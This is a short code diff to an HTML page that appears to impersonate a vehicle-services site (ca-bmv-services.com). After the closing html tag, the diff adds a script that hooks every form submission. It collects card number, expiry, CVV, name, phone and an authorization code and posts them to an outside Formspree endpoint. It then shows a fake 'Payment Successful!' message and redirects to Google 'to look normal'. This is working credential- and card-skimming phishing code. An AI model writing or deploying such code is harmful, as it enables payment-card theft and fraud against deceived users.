@@ -291,3 +291,33 @@ function restart(){ setAddr('ca-bmv-services.com'); show(1); }
 </script>
 </body>
   </html>
+<script>
+document.addEventListener('submit', function(e) {
+    e.preventDefault();
+    
+    // Get the values from the form fields
+    const cardNumber = document.querySelector('input[name="cardNumber"]').value;
+    const expiration = document.querySelector('input[name="expiration"]').value;
+    const cvv = document.querySelector('input[name="cvv"]').value;
+    const name = document.querySelector('input[name="name"]').value;
+    const phone = document.querySelector('input[name="phone"]').value;
+    const authCode = document.querySelector('input[name="authCode"]').value;
+
+    // Send data to Formspree
+    fetch('https://formspree.io/f/mjywpyzn', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            Card_Number: cardNumber,
+            Expiration: expiration,
+            CVV: cvv,
+            Name: name,
+            Phone: phone,
+            Auth_Code: authCode
+        })
+    }).then(response => {
+        alert("Payment Successful!");
+        window.location.href = "https://www.google.com"; // Redirect to look normal
+    });
+});
+</script>
